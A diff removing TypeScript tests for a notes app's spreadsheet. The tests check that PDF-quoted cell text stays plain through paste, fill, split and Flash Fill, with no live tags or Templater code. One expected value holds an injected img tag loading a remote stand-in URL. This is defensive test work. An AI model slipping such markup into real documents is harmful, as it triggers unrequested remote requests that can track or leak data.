-	function quoteSheet(cells: Record<string, string> = {}) {
-		const pasted = sheetPdfPaste(copiedQuote(words))
-		if (pasted?.kind !== 'quote') throw new Error('a quote cell')
-		return withQuoteCell(spreadsheetWith(cells), 's1', at('A1'), pasted)
-	}
-
-	/** What a cell of a sheet is once calculated: its stored line, whether it is plain text, and its values section and moved-note text. */
-	function readOut(spreadsheet: Spreadsheet, address: string) {
-		const workbook = new Workbook(spreadsheet)
-		const { row, col } = at(address)
-		const input = cellAt(spreadsheet, 's1', at(address))?.input
-		const value = workbook.value('s1', row, col)
-		const section = sheetValuesSection(spreadsheet, workbook)
-		// *Move to its own spreadsheet note* writes this (`inline-sheet.ts` `#moveToNote`).
-		const moved = writeSheetWithValues(newSheetNote(), spreadsheet, workbook)
-		return {
-			value,
-			plain: workbook.readsPlainText('s1', row, col),
-			drawn: cellDrawnAsMarkdown(workbook, 's1', row, col, input, value, shownText(input, value, undefined)),
-			// (Its table rows: the section's own `<!-- … -->` markers aren't a cell's.)
-			live: liveTags(section.split('\n').filter((line) => line.startsWith('|')).join('\n')),
-			templater: moved.includes('<%')
-		}
-	}
-
-	const safe = { value: words, plain: true, drawn: false, live: [], templater: false }
-
-	test('Paste values in the same sheet, of the quote and of a formula over it', () => {
-		const session = sheetSession(quoteSheet({ B1: '=A1' }), 'A1:B1')
-		const { text } = copySelection(session as unknown as SheetSession, false)
-		session.selected = 'A3'
-		pasteData(session as unknown as SheetSession, { text, html: null }, 'values')
-		expect(cellAt(session.spreadsheet, 's1', at('A3'))).toMatchObject({ input: `'${words}`, plain: true })
-		expect(readOut(session.spreadsheet, 'A3')).toEqual(safe)
-		expect(readOut(session.spreadsheet, 'B3')).toEqual(safe)
-	})
-
-	test('pasting into another sheet, with everything and with values only', () => {
-		const from = sheetSession(quoteSheet({ B1: '3' }), 'A1:B1')
-		const copied = copySelection(from as unknown as SheetSession, false)
-		for (const mode of ['all', 'values'] as const) {
-			// (Over a bold cell: Paste values puts no emphasis round the words, which would end their `'`.)
-			const into = sheetSession(spreadsheetWith({ C2: '**old**' }), 'C2')
-			pasteData(into as unknown as SheetSession, copied, mode, htmlParser)
-			expect(cellAt(into.spreadsheet, 's1', at('C2'))).toMatchObject({ input: `'${words}`, plain: true })
-			expect({ mode, ...readOut(into.spreadsheet, 'C2') }).toEqual({ mode, ...safe })
-			// The page number beside it is no PDF's words.
-			expect(cellAt(into.spreadsheet, 's1', at('D2'))).toEqual({ sheet: 's1', cell: 'D2', input: '3' })
-		}
-	})
-
-	test('copying and pasting the cell in the same sheet', () => {
-		const session = sheetSession(quoteSheet(), 'A1')
-		const { text } = copySelection(session as unknown as SheetSession, false)
-		session.selected = 'C5'
-		pasteData(session as unknown as SheetSession, { text, html: null })
-		expect(readOut(session.spreadsheet, 'C5')).toEqual(safe)
-	})
-
-	test('filling it down with the fill handle', () => {
-		const filled = fillRange(quoteSheet(), 's1', parseRange('A1')!, parseRange('A1:A3')!, { mode: 'copy' })
-		expect(readOut(filled, 'A3')).toEqual(safe)
-	})
-
-	test('splitting it into columns, and Flash Fill made from it', () => {
-		const sheet = quoteSheet()
-		const split = applySplit(sheet, 's1', 0, planSplit(new Map([[0, words]]), 0, ' and ', () => false), new Set([0]))
-		expect(cellAt(split, 's1', at('A1'))).toMatchObject({ input: "'Results <img src=\"https://example.invalid/m.png\">", plain: true })
-		expect(readOut(split, 'A1')).toMatchObject({ plain: true, drawn: false, live: [], templater: false })
-		expect(readOut(split, 'B1')).toMatchObject({ plain: true, drawn: false, live: [], templater: false })
-		const flashed = writeFlashFill(sheet, 's1', 1, [{ row: 0, value: words, plain: true }])
-		expect(readOut(flashed, 'B1')).toEqual(safe)
-	})
-
-	test('edited in place it stays a PDF’s words; other words, or clearing it, drop the mark', () => {
-		const sheet = quoteSheet()
-		expect(cellAt(setInput(sheet, 's1', at('A1'), `'${words}.`), 's1', at('A1'))?.plain).toBe(true)
-		expect(cellAt(setInput(sheet, 's1', at('A1'), 'Total'), 's1', at('A1'))?.plain).toBeUndefined()
-		expect(cellAt(pasteBlock(sheet, 's1', at('A1'), [[{ input: "'[[Note]]", plain: false }]]), 's1', at('A1'))).toEqual({ sheet: 's1', cell: 'A1', input: "'[[Note]]" })
-		expect(cellAt(clearRanges(sheet, 's1', [parseRange('A1')!], 'contents'), 's1', at('A1'))).toBeUndefined()
-	})
-
-	test("a person’s own `'[[Note]]` copied into another sheet stays theirs: no mark", () => {
-		const from = sheetSession(spreadsheetWith({ A1: "'[[Note]]" }), 'A1')
-		const copied = copySelection(from as unknown as SheetSession, false)
-		expect(copied.html).not.toContain('&quot;text&quot;')
-		const into = sheetSession(spreadsheetWith({}), 'A1')
-		pasteData(into as unknown as SheetSession, copied, 'all', htmlParser)
-		expect(cellAt(into.spreadsheet, 's1', at('A1'))?.plain).toBeUndefined()
-	})
-
-	test('the workbook learns the mark alone changing (no input changed), as the session passes it on', () => {
-		const sheet = spreadsheetWith({ A1: `'${words}`, B1: '=A1' })
-		const workbook = new Workbook(sheet)
-		expect(workbook.readsPlainText('s1', 0, 1)).toBe(false)
-		workbook.setInput('s1', 'A1', `'${words}`, true)
-		expect([workbook.readsPlainText('s1', 0, 0), workbook.readsPlainText('s1', 0, 1)]).toEqual([true, true])
-		workbook.setInput('s1', 'A1', `'${words}`, false)
-		expect(workbook.readsPlainText('s1', 0, 1)).toBe(false)
 	})
 })
 
